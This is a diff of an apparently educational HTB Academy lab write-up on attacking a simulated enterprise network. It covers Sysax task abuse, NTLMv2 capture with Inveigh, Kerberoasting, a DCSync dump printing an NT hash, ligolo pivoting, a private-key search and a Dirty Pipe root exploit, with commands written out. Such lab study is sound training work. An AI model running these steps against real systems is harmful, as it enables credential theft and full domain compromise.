 ![Figure 83.1 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p083_01.jpg)
-*_Figure 83.1 — Lab execution and output verification (Page 83)_*
+*Figure 83.1 — Lab execution and output verification (Page 83)*
 
 ![Figure 83.2 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p083_02.jpg)
-*_Figure 83.2 — Lab execution and output verification (Page 83)_*
+*Figure 83.2 — Lab execution and output verification (Page 83)*
 
 ![Figure 83.3 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p083_03.jpg)
-*_Figure 83.3 — Lab execution and output verification (Page 83)_*
+*Figure 83.3 — Lab execution and output verification (Page 83)*
 
 
 Here we are.
-Lets run application enumeration with powershell, using the commands:
+Let's run application enumeration with powershell, using the commands:
 $INSTALLED = Get-ItemProperty
 HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*
 | Select-Object DisplayName, DisplayVersion, InstallLocation
@@ -2179,10 +2230,10 @@ The 'Sysax FTP Automation 6' looks interesting.
 Simple google search:
 
 ![Figure 84.1 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p084_01.jpg)
-*_Figure 84.1 — Lab execution and output verification (Page 84)_*
+*Figure 84.1 — Lab execution and output verification (Page 84)*
 
 ![Figure 84.2 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p084_02.jpg)
-*_Figure 84.2 — Lab execution and output verification (Page 84)_*
+*Figure 84.2 — Lab execution and output verification (Page 84)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2192,13 +2243,13 @@ net localgroup administrators ilfserveradm /add
 ```
 
 ![Figure 85.1 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p085_01.png)
-*_Figure 85.1 — Lab execution and output verification (Page 85)_*
+*Figure 85.1 — Lab execution and output verification (Page 85)*
 
 ![Figure 85.2 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p085_02.jpg)
-*_Figure 85.2 — Lab execution and output verification (Page 85)_*
+*Figure 85.2 — Lab execution and output verification (Page 85)*
 
 
-Lets open in File explorer the path in which the application is located -
+Let's open in File explorer the path in which the application is located -
 'C:\Program Files (x86)\SysaxAutomation':
 
 And we open 'sysaxschedscp.exe' (both cmd and double click will do).
@@ -2207,24 +2258,24 @@ We select 'Setup Scheduled/Triggered Tasks'.
 →
 
 ![Figure 86.1 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p086_01.jpg)
-*_Figure 86.1 — Lab execution and output verification (Page 86)_*
+*Figure 86.1 — Lab execution and output verification (Page 86)*
 
 ![Figure 86.2 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p086_02.jpg)
-*_Figure 86.2 — Lab execution and output verification (Page 86)_*
+*Figure 86.2 — Lab execution and output verification (Page 86)*
 
 
 Add Task (Triggered)  →
 
-Lets give a name to our task, monitor the folder
+Let's give a name to our task, monitor the folder
 'C:\Users\ilfserveradm\Documents' and check the 'Run task if a file is added to
 the monitor folder or subfolder(s)' box'.
 →
 
 ![Figure 87.1 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p087_01.jpg)
-*_Figure 87.1 — Lab execution and output verification (Page 87)_*
+*Figure 87.1 — Lab execution and output verification (Page 87)*
 
 ![Figure 87.2 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p087_02.jpg)
-*_Figure 87.2 — Lab execution and output verification (Page 87)_*
+*Figure 87.2 — Lab execution and output verification (Page 87)*
 
 
 We select 'Run any other Program', and put in it our 'pwn.bat' program
@@ -2239,23 +2290,23 @@ Basically what we did – is whenever a file is created/added in
 privileges, adding our user to the Administrator group.
 
 ![Figure 88.1 — Lab execution and output verification (Page 88)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p088_01.jpg)
-*_Figure 88.1 — Lab execution and output verification (Page 88)_*
+*Figure 88.1 — Lab execution and output verification (Page 88)*
 
 ![Figure 88.2 — Lab execution and output verification (Page 88)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p088_02.jpg)
-*_Figure 88.2 — Lab execution and output verification (Page 88)_*
+*Figure 88.2 — Lab execution and output verification (Page 88)*
 
 
-Lets add a file:
+Let's add a file:
 
 
-Now lets check the Administrators group:
+Now let's check the Administrators group:
 ```bash
 net localgroup administrators
 ```
 
 
 Here we are!
-Lets restart the machine for the modification to take effect:
+Let's restart the machine for the modification to take effect:
 shutdown /l
 
 now we are free to go to the Administrator's Desktop:
@@ -2263,16 +2314,16 @@ now we are free to go to the Administrator's Desktop:
 And take the flag!
 
 ![Figure 89.1 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p089_01.png)
-*_Figure 89.1 — Lab execution and output verification (Page 89)_*
+*Figure 89.1 — Lab execution and output verification (Page 89)*
 
 ![Figure 89.2 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p089_02.jpg)
-*_Figure 89.2 — Lab execution and output verification (Page 89)_*
+*Figure 89.2 — Lab execution and output verification (Page 89)*
 
 ![Figure 89.3 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p089_03.jpg)
-*_Figure 89.3 — Lab execution and output verification (Page 89)_*
+*Figure 89.3 — Lab execution and output verification (Page 89)*
 
 ![Figure 89.4 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p089_04.jpg)
-*_Figure 89.4 — Lab execution and output verification (Page 89)_*
+*Figure 89.4 — Lab execution and output verification (Page 89)*
 
 
 > **Lab Question (Page 90)**: Obtain the NTLMv2 password hash for the mpalledorous user and crack it to reveal the cleartext value. Submit the user's password as your answer .
@@ -2283,14 +2334,14 @@ And take the flag!
 #### Technical Methodology & Exploit Execution:
 
 we will use Inveigh – hashes interception tool.
-First lets get that on MS01 – we will download it on the pwnbox (save it as
+First let's get that on MS01 – we will download it on the pwnbox (save it as
 Inveigh.zip), use
 ```bash
 scp -i id_rsa Inveigh.zip
 ```
 root@monitoring.inlanefreight.local:/root
 to get it to dmz01.
-Once the tool is on dmz01, lets open python listener on port 20000
+Once the tool is on dmz01, let's open python listener on port 20000
 ```bash
 python3 -m http.server 20000
 ```
@@ -2311,7 +2362,7 @@ Open a new powershell AS ADMINISTRATOR, and cd to
 There, we run Inveigh using the commands:
 
 ![Figure 90.1 — Lab execution and output verification (Page 90)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p090_01.jpg)
-*_Figure 90.1 — Lab execution and output verification (Page 90)_*
+*Figure 90.1 — Lab execution and output verification (Page 90)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2321,13 +2372,13 @@ hashcat -m 5600 hash.txt rockyou.txt
 ```
 
 ![Figure 91.1 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p091_01.jpg)
-*_Figure 91.1 — Lab execution and output verification (Page 91)_*
+*Figure 91.1 — Lab execution and output verification (Page 91)*
 
 ![Figure 91.2 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p091_02.jpg)
-*_Figure 91.2 — Lab execution and output verification (Page 91)_*
+*Figure 91.2 — Lab execution and output verification (Page 91)*
 
 ![Figure 91.3 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p091_03.jpg)
-*_Figure 91.3 — Lab execution and output verification (Page 91)_*
+*Figure 91.3 — Lab execution and output verification (Page 91)*
 
 
 ### Active Directory Compromise
@@ -2344,16 +2395,18 @@ Administrator hold on 'MS01') – we are provided with the credentials
 'mssqladm:DBAilfreight1!', supposedly obtained from the active directory
 environment.
 Back on 'DEV01' , where we have our PowerView.ps1 in
-'C:\DotNetNuke\Portals\0' – lets check for 'mssqladm' rights with the same
+'C:\DotNetNuke\Portals\0' – let's check for 'mssqladm' rights with the same
 technique used the previous time:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 
 $sid = Convert-NameToSid mssqladm
+```
 
-Get-DomainObjectACL -ResolveGUIDs -Identity * |
-?{$_.SecurityIdentifier -eq $sid}
+```powershell
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ?{$_.SecurityIdentifier -eq $sid}
+```
+
 *reminder, command execution might take some time. *
 
 'mssqladm' has GenericWrite rights over 'ttimmons' . (for more information on
@@ -2362,35 +2415,38 @@ Enumeration (page 32), for our purposes – we can assign SPN on 'ttimmons'
 user.
 
 ![Figure 92.1 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p092_01.jpg)
-*_Figure 92.1 — Lab execution and output verification (Page 92)_*
+*Figure 92.1 — Lab execution and output verification (Page 92)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-Set-DomainObject -credential $Cred -Identity ttimmons -SET
-@{serviceprincipalname='acmetesting/LEGIT'} -Verbose
+```powershell
+Set-DomainObject -credential $Cred -Identity ttimmons -SET @{serviceprincipalname='acmetesting/LEGIT'} -Verbose
+```
 
 
 The SPN is set and ready.
-Lets attack it on the pwnbox,using the command:
-GetUserSPNs.py -dc-ip 172.16.8.3
-INLANEFREIGHT.LOCAL/mssqladm -request-user ttimmons
+Let's attack it on the pwnbox,using the command:
+
+```bash
+GetUserSPNs.py -dc-ip 172.16.8.3 INLANEFREIGHT.LOCAL/mssqladm -request-user ttimmons
+```
 
 
-Lets put the kerberos hash in 'hash.txt' , using the rockyou.txt wordlist. we run
+Let's put the kerberos hash in 'hash.txt' , using the rockyou.txt wordlist. we run
 the command:
 ```bash
 hashcat -m 13100 hash.txt rockyou.txt
 ```
 
 ![Figure 93.1 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p093_01.jpg)
-*_Figure 93.1 — Lab execution and output verification (Page 93)_*
+*Figure 93.1 — Lab execution and output verification (Page 93)*
 
 ![Figure 93.2 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p093_02.jpg)
-*_Figure 93.2 — Lab execution and output verification (Page 93)_*
+*Figure 93.2 — Lab execution and output verification (Page 93)*
 
 ![Figure 93.3 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p093_03.jpg)
-*_Figure 93.3 — Lab execution and output verification (Page 93)_*
+*Figure 93.3 — Lab execution and output verification (Page 93)*
 
 
 > **Lab Question (Page 94)**: After obtaining Domain Admin rights, authenticate to the domain controller and submit the contents of the flag.txt file on the Administrator Desktop.
@@ -2400,32 +2456,34 @@ hashcat -m 13100 hash.txt rockyou.txt
 
 #### Technical Methodology & Exploit Execution:
 
-now that we have 'ttimmons' credentials – lets check what rights he
+now that we have 'ttimmons' credentials – let's check what rights he
 has, using the same method (on the same 'DEV01' reverse shell):
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 
 $sid = Convert-NameToSid ttimmons
+```
 
-Get-DomainObjectACL -ResolveGUIDs -Identity * |
-?{$_.SecurityIdentifier -eq $sid}
+```powershell
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ?{$_.SecurityIdentifier -eq $sid}
+```
 
 
 'ttimmons' has GenericAll rights over Server Admins.
 
 ![Figure 94.1 — Lab execution and output verification (Page 94)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p094_01.jpg)
-*_Figure 94.1 — Lab execution and output verification (Page 94)_*
+*Figure 94.1 — Lab execution and output verification (Page 94)*
 
 ![Figure 94.2 — Lab execution and output verification (Page 94)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p094_02.jpg)
-*_Figure 94.2 — Lab execution and output verification (Page 94)_*
+*Figure 94.2 — Lab execution and output verification (Page 94)*
 
 
-Now lets check what rights 'Server Admins' has:
+Now let's check what rights 'Server Admins' has:
 $sid = Convert-NameToSid "Server Admins"
 
-Get-DomainObjectACL -ResolveGUIDs -Identity * |
-?{$_.SecurityIdentifier -eq $sid}
+```powershell
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ?{$_.SecurityIdentifier -eq $sid}
+```
 
 
 'Server Admins' has the rights of 'DS-Replication-Get-Changes-In-Filtered-Set',
@@ -2435,22 +2493,25 @@ to the 'Active Directory Enumeration & Attacks' writeup – DCSync section, page
 42).
 What it means, is that we can perform DCSync attack with 'ttimmons' User
 through 'Server Admins' group.
-First lets exert 'ttimmons' GenricAll right to add himself to 'Server Admins' , we
+First let's exert 'ttimmons' GenricAll right to add himself to 'Server Admins' , we
 will use the commands:
 
 ![Figure 95.1 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p095_01.jpg)
-*_Figure 95.1 — Lab execution and output verification (Page 95)_*
+*Figure 95.1 — Lab execution and output verification (Page 95)*
 
 ![Figure 95.2 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p095_02.jpg)
-*_Figure 95.2 — Lab execution and output verification (Page 95)_*
+*Figure 95.2 — Lab execution and output verification (Page 95)*
 
 ![Figure 95.3 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p095_03.jpg)
-*_Figure 95.3 — Lab execution and output verification (Page 95)_*
+*Figure 95.3 — Lab execution and output verification (Page 95)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```bash
 secretsdump.py ttimmons@172.16.8.3 -just-dc-ntlm | grep
+```
+
 Administrator
 
 
@@ -2465,10 +2526,10 @@ fd1f7e5564060258ea787ddbb6e6afa2
 ```
 
 ![Figure 96.1 — Lab execution and output verification (Page 96)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p096_01.jpg)
-*_Figure 96.1 — Lab execution and output verification (Page 96)_*
+*Figure 96.1 — Lab execution and output verification (Page 96)*
 
 ![Figure 96.2 — Lab execution and output verification (Page 96)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p096_02.jpg)
-*_Figure 96.2 — Lab execution and output verification (Page 96)_*
+*Figure 96.2 — Lab execution and output verification (Page 96)*
 
 
 > **Lab Question (Page 97)**: Compromise the INLANEFREIGHT .LOCAL domain and dump the NTDS database. Submit the NT hash of the Administrator account as your answer .
@@ -2482,13 +2543,13 @@ while obtaining the DC01 flag in the Administrator's Desktop, we
 obtained its NTLM hash using 'DCSync' attack:
 
 ![Figure 97.1 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p097_01.jpg)
-*_Figure 97.1 — Lab execution and output verification (Page 97)_*
+*Figure 97.1 — Lab execution and output verification (Page 97)*
 
 ![Figure 97.2 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p097_02.jpg)
-*_Figure 97.2 — Lab execution and output verification (Page 97)_*
+*Figure 97.2 — Lab execution and output verification (Page 97)*
 
 ![Figure 97.3 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p097_03.jpg)
-*_Figure 97.3 — Lab execution and output verification (Page 97)_*
+*Figure 97.3 — Lab execution and output verification (Page 97)*
 
 
 ### Post-Exploitation
@@ -2505,7 +2566,7 @@ Administrator hold on 'DC01' + dumping the NTDS database) – we are told that
 there is this 'MGMT01' host, however such a host can not be in the internal
 network we had just compromised (as we compromised all machines in that
 internal network). So there must be a second internal network.
-Lets run
+Let's run
 ipconfig
 in 'DC01':
 
@@ -2515,7 +2576,7 @@ interface name 'Ethernet1' which 'DC01' IP address in that network is
 network's address is '172.16.9.0' .
 
 ![Figure 98.1 — Lab execution and output verification (Page 98)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p098_01.jpg)
-*_Figure 98.1 — Lab execution and output verification (Page 98)_*
+*Figure 98.1 — Lab execution and output verification (Page 98)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2533,16 +2594,16 @@ there is one active host (besides our own) – 172.16.9.25. that must be
 'MGMT01'.
 
 ![Figure 99.1 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p099_01.png)
-*_Figure 99.1 — Lab execution and output verification (Page 99)_*
+*Figure 99.1 — Lab execution and output verification (Page 99)*
 
 ![Figure 99.2 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p099_02.jpg)
-*_Figure 99.2 — Lab execution and output verification (Page 99)_*
+*Figure 99.2 — Lab execution and output verification (Page 99)*
 
 ![Figure 99.3 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p099_03.jpg)
-*_Figure 99.3 — Lab execution and output verification (Page 99)_*
+*Figure 99.3 — Lab execution and output verification (Page 99)*
 
 ![Figure 99.4 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p099_04.jpg)
-*_Figure 99.4 — Lab execution and output verification (Page 99)_*
+*Figure 99.4 — Lab execution and output verification (Page 99)*
 
 
 We need to examine further that machines from the pwnbox (as there there
@@ -2570,19 +2631,19 @@ writeup (page 50). I will not go through it again, and the rest of the setup wil
 assume this part is up and running, and all installations are set. *
 
 ![Figure 100.1 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p100_01.png)
-*_Figure 100.1 — Lab execution and output verification (Page 100)_*
+*Figure 100.1 — Lab execution and output verification (Page 100)*
 
 
 For the coming parts, this video is helpful for setting double ligolo pivot.
-Ok lets setup the dmz01  →  MGMT01 pivot:
+Ok let's setup the dmz01  →  MGMT01 pivot:
 We will do the same process concept we did setting the original ligolo pivot.
-Lets get to the pwnbox windows agent and linux proxy.
+Let's get to the pwnbox windows agent and linux proxy.
 The linux proxy should already be installed in the pwnbox from the first Ligolo
 setup, but just in case, it can be downloaded here.
 The windows agent can be downloaded here. We will save it in the pwnbox as
 'windows_agent.zip'
 
-Lets get both tools from the pwnbox to dmz01, using the commands:
+Let's get both tools from the pwnbox to dmz01, using the commands:
 ```bash
 scp -i id_rsa proxy.gz
 ```
@@ -2594,44 +2655,43 @@ scp -i id_rsa windows_agent.zip
 root@monitoring.inlanefreight.local:/root
 
 ![Figure 101.1 — Lab execution and output verification (Page 101)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p101_01.jpg)
-*_Figure 101.1 — Lab execution and output verification (Page 101)_*
+*Figure 101.1 — Lab execution and output verification (Page 101)*
 
 ![Figure 101.2 — Lab execution and output verification (Page 101)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p101_02.jpg)
-*_Figure 101.2 — Lab execution and output verification (Page 101)_*
+*Figure 101.2 — Lab execution and output verification (Page 101)*
 
 
 #### Technical Methodology & Exploit Execution:
 
 ```bash
-iwr -uri http://172.16.8.120:20000/windows_agent.zip -
-outfile windows_agent.zip
+iwr -uri http://172.16.8.120:20000/windows_agent.zip -outfile windows_agent.zip
 ```
 
 
 We have the zip file in DC01:
 
-Lets unzip it:
+Let's unzip it:
 Expand-Archive -Path ".\windows_agent.zip" -DestinationPath
 ".\agent"
 *in the destination path we remove the 'windows' , we only keet the 'agent' for
 consistency. *:
 
 ![Figure 102.1 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p102_01.jpg)
-*_Figure 102.1 — Lab execution and output verification (Page 102)_*
+*Figure 102.1 — Lab execution and output verification (Page 102)*
 
 ![Figure 102.2 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p102_02.jpg)
-*_Figure 102.2 — Lab execution and output verification (Page 102)_*
+*Figure 102.2 — Lab execution and output verification (Page 102)*
 
 ![Figure 102.3 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p102_03.jpg)
-*_Figure 102.3 — Lab execution and output verification (Page 102)_*
+*Figure 102.3 — Lab execution and output verification (Page 102)*
 
 ![Figure 102.4 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p102_04.jpg)
-*_Figure 102.4 — Lab execution and output verification (Page 102)_*
+*Figure 102.4 — Lab execution and output verification (Page 102)*
 
 
 Here is the output directory, in it the agent's executable.
 
-Back to dmz01 – lets extract the proxy.gz and set the ligolo interface relevant ip
+Back to dmz01 – let's extract the proxy.gz and set the ligolo interface relevant ip
 routes (observe that this time the network's address is '172.16.9.0' – of the
 second internal network (of MGMT01):
 ```bash
@@ -2642,27 +2702,30 @@ sudo ip route add 172.16.9.0/24 dev ligolo;
 ```
 
 
-Now, lets run the proxy in dmz01:
+Now, let's run the proxy in dmz01:
+
+```bash
 ./proxy -selfcert
+```
 
 ![Figure 103.1 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p103_01.jpg)
-*_Figure 103.1 — Lab execution and output verification (Page 103)_*
+*Figure 103.1 — Lab execution and output verification (Page 103)*
 
 ![Figure 103.2 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p103_02.jpg)
-*_Figure 103.2 — Lab execution and output verification (Page 103)_*
+*Figure 103.2 — Lab execution and output verification (Page 103)*
 
 ![Figure 103.3 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p103_03.jpg)
-*_Figure 103.3 — Lab execution and output verification (Page 103)_*
+*Figure 103.3 — Lab execution and output verification (Page 103)*
 
 
-Back on DC01, lets execute the agent:
+Back on DC01, let's execute the agent:
 .\agent\agent.exe -connect 172.16.8.120:11601 -ignore-cert
 Observe the IP is 'dmz01' IP:
 
 
 Back on the dmz01 proxy:
 
-Lets enter:
+Let's enter:
 session
 1
 start
@@ -2676,16 +2739,16 @@ Ok, now we have the original pivoting from the pwnbox to the internal
 network1 (172.16.8.0), and from dmz01 to the internal network2(172.16.9.0).
 
 ![Figure 104.1 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p104_01.jpg)
-*_Figure 104.1 — Lab execution and output verification (Page 104)_*
+*Figure 104.1 — Lab execution and output verification (Page 104)*
 
 ![Figure 104.2 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p104_02.png)
-*_Figure 104.2 — Lab execution and output verification (Page 104)_*
+*Figure 104.2 — Lab execution and output verification (Page 104)*
 
 ![Figure 104.3 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p104_03.jpg)
-*_Figure 104.3 — Lab execution and output verification (Page 104)_*
+*Figure 104.3 — Lab execution and output verification (Page 104)*
 
 ![Figure 104.4 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p104_04.jpg)
-*_Figure 104.4 — Lab execution and output verification (Page 104)_*
+*Figure 104.4 — Lab execution and output verification (Page 104)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2696,23 +2759,23 @@ sudo ip route add 172.16.9.0/24 dev ligolo;
 to add the internal network2 – 172.16.9.0/24 to the pwnbox's routing table.
 
 
-Lets try again:
+Let's try again:
 
 We have a connection from pwnbox to MGMT01!
 Now we can analyze the machine using the tools in the pwnbox without
 needlessly complex transfers of tools (which often get botched).
 
 ![Figure 105.1 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p105_01.jpg)
-*_Figure 105.1 — Lab execution and output verification (Page 105)_*
+*Figure 105.1 — Lab execution and output verification (Page 105)*
 
 ![Figure 105.2 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p105_02.jpg)
-*_Figure 105.2 — Lab execution and output verification (Page 105)_*
+*Figure 105.2 — Lab execution and output verification (Page 105)*
 
 ![Figure 105.3 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p105_03.jpg)
-*_Figure 105.3 — Lab execution and output verification (Page 105)_*
+*Figure 105.3 — Lab execution and output verification (Page 105)*
 
 
-Lets run nmap scan:
+Let's run nmap scan:
 ```bash
 nmap 172.16.9.25 -sV -p 1-10000
 ```
@@ -2720,20 +2783,22 @@ nmap 172.16.9.25 -sV -p 1-10000
 
 We are dealing with a Linux machine, with ssh open.
 However we do not have any credentials, or keys to enter the machine.
-Lets have a re-inspection for the share 'Department Shares' – which we already
+Let's have a re-inspection for the share 'Department Shares' – which we already
 dealt with in 'Lateral Movement' section, and is located in the folder
 'C:\Department Shares'.
 We already made credentials search there and found whatever credentials we
-needed back then, so lets run instead a search for RSA keys. As the private key
+needed back then, so let's run instead a search for RSA keys. As the private key
 format is known – we may expect the keywords: 'PRIVATE KEY' will appear in
-the private keys, so lets look for that:
-Get-ChildItem -Path "C:\Department Shares" -Recurse -
-ErrorAction SilentlyContinue -Force | Select-String -Pattern
-"PRIVATE KEY" -ErrorAction SilentlyContinue | Select-Object
+the private keys, so let's look for that:
+
+```powershell
+Get-ChildItem -Path "C:\Department Shares" -Recurse -ErrorAction SilentlyContinue -Force | Select-String -Pattern "PRIVATE KEY" -ErrorAction SilentlyContinue | Select-Object
+```
+
 -ExpandProperty Path -Unique
 
 
-There are 3 keys,  all of which in the same 'Netowrking' folder, lets get their
+There are 3 keys,  all of which in the same 'Netowrking' folder, let's get their
 content to the pwnbox (copy-paste will be the quickiest).
 *note – when I did all those operations I opened a new Administrator WinRM
 session to DC01, which made the old one running the ligolo agent get closes,
@@ -2741,10 +2806,10 @@ for the next parts – reconnect to DC01, and re-establish the double pivot from
 the pwnbox to the MGMT01. *
 
 ![Figure 106.1 — Lab execution and output verification (Page 106)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p106_01.jpg)
-*_Figure 106.1 — Lab execution and output verification (Page 106)_*
+*Figure 106.1 — Lab execution and output verification (Page 106)*
 
 ![Figure 106.2 — Lab execution and output verification (Page 106)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p106_02.jpg)
-*_Figure 106.2 — Lab execution and output verification (Page 106)_*
+*Figure 106.2 — Lab execution and output verification (Page 106)*
 
 
 When all files are transferred, we will have them on the pwnbox:
@@ -2758,7 +2823,7 @@ chmod 600 *id_rsa
 
 This command will change the permissions of all the keys to 600 at once.
 
-Lets login to 'ssmallsadm' user
+Let's login to 'ssmallsadm' user
 ```bash
 ssh -i ssmallsadm-id_rsa ssmallsadm@172.16.9.25
 ```
@@ -2770,16 +2835,16 @@ And run 'ls' to confirm flag's existence, and get the flag:
 there. *
 
 ![Figure 107.1 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p107_01.jpg)
-*_Figure 107.1 — Lab execution and output verification (Page 107)_*
+*Figure 107.1 — Lab execution and output verification (Page 107)*
 
 ![Figure 107.2 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p107_02.jpg)
-*_Figure 107.2 — Lab execution and output verification (Page 107)_*
+*Figure 107.2 — Lab execution and output verification (Page 107)*
 
 ![Figure 107.3 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p107_03.jpg)
-*_Figure 107.3 — Lab execution and output verification (Page 107)_*
+*Figure 107.3 — Lab execution and output verification (Page 107)*
 
 ![Figure 107.4 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p107_04.jpg)
-*_Figure 107.4 — Lab execution and output verification (Page 107)_*
+*Figure 107.4 — Lab execution and output verification (Page 107)*
 
 
 > **Lab Question (Page 108)**: Escalate privileges to root on the MGMT01 host. Submit the contents of the flag.txt file in the /root directory.
@@ -2797,11 +2862,11 @@ to get grasp on the OS versions, including the kernel version:
 *we can also run 'uname -r' to get ONLY the kernel version:
 
 *
-The kernel vesion is 5.10.0-051000-generic.
-Referring to 'Linux Privilge Escelation' writeup – this kernel version is
+The kernel version is 5.10.0-051000-generic.
+Referring to 'Linux Privilge Escalation' writeup – this kernel version is
 vulnerable to 'Dirty Pipe' vulnerability (CVE-2022-0847) (page 11 in the
 writeup).
-Lets download the exploit here, unzip the download
+Let's download the exploit here, unzip the download
 
 We copy the content of 'exploit-1.c' (we can use both 'exploit-1.c' and 'exploit-
 2.c' and both will work – however 'exploit-1' is quicker).
@@ -2810,13 +2875,13 @@ we open it with vim:
 vim exploit-1.c
 
 ![Figure 108.1 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p108_01.jpg)
-*_Figure 108.1 — Lab execution and output verification (Page 108)_*
+*Figure 108.1 — Lab execution and output verification (Page 108)*
 
 ![Figure 108.2 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p108_02.jpg)
-*_Figure 108.2 — Lab execution and output verification (Page 108)_*
+*Figure 108.2 — Lab execution and output verification (Page 108)*
 
 ![Figure 108.3 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p108_03.jpg)
-*_Figure 108.3 — Lab execution and output verification (Page 108)_*
+*Figure 108.3 — Lab execution and output verification (Page 108)*
 
 
 enter 'i' for insert mode, and paste the copied c code to the file
@@ -2824,17 +2889,21 @@ enter 'i' for insert mode, and paste the copied c code to the file
 Exit from insert mode with 'ctrl +c'
 Save (':wa!' – then :q to quit)
 compile
+
+```bash
 gcc exploit-1.c -o exploit-1
+```
+
 and run:
 
 The execution will spawn for us root shell, we confirm we are root with
 'whoami', and then we simply cat the flag from '/root/flag.txt'.
 
 ![Figure 109.1 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p109_01.jpg)
-*_Figure 109.1 — Lab execution and output verification (Page 109)_*
+*Figure 109.1 — Lab execution and output verification (Page 109)*
 
 ![Figure 109.2 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p109_02.jpg)
